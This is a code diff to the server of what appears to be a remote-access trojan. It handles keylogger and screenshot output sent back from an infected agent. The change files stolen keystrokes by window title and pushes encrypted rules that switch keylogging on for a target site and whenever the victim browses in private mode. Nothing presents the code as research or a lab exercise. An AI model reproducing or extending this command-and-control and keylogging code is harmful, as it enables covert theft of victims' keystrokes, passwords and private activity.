@@ -292,7 +292,6 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                         screenshot.write(outputt.ScreenshotFile)
 
                 elif Protobuftype == "KeyLoggerOutput":
-                    print("IT WORKS")
                     outputt = Serialize_pb2.KeyLoggerOutput()
                     outputt.ParseFromString(outputb)
                     date = datetime.today().strftime('%Y-%m-%d')
@@ -300,8 +299,7 @@ def ReceiveCommandOutputOrProtoBufMessage(conn, symmetricKey):
                         os.mkdir(os.path.join(current_dir, "KeyLogs"))
                     if not os.path.exists(os.path.join(current_dir, "KeyLogs", date)):
                         os.mkdir(os.path.join(current_dir, "KeyLogs", date))
-
-                    with open(os.path.join(current_dir, "KeyLogs", date, "keylog.txt"), "a") as keylog:
+                    with open(os.path.join(current_dir, "KeyLogs", date, outputt.WindowTitle + ".txt"), "a") as keylog:
                         keylog.write(outputt.Log)
                     
 
@@ -410,7 +408,7 @@ def main(oldKey):
                                         conn.send(ConvertToClientReadableMessage(encrypt(b'yes', symmetricKey)).decode().encode('utf-8'))
                                         link = base62.encodebytes(b'http://example.com/rules.xml')
                                         # + b'"' + link.encode('utf-8') + b'"'
-                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.StartKeyLog()}</if><if>[Browser.CurrentSite() != "BpvTv9A46Pl6Ent"]{System.StopKeyLog()}</if></rule>', symmetricKey)).decode().encode('utf-8'))
+                                        conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.StartKeyLog()}</if><if>[Browser.CurrentSite() != "BpvTv9A46Pl6Ent"]{System.StopKeyLog()}</if><if>[Browser.IsPrivateMode()]{System.StartKeyLog()}</if><if>[!Browser.IsPrivateMode()]{System.StopKeyLog()}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                         # conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.CurrentSite() == "BpvTv9A46Pl6Ent"]{System.ScreenShotDesktop()}</if><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                         #conn.send(ConvertToClientReadableMessage(encrypt(b'<rule><if>[Browser.IsPrivateMode()]{<every>[1]{Test.Print(The best2)}</every>}</if></rule>', symmetricKey)).decode().encode('utf-8'))
                                     CommandTheAgent(conn, symmetricKey)
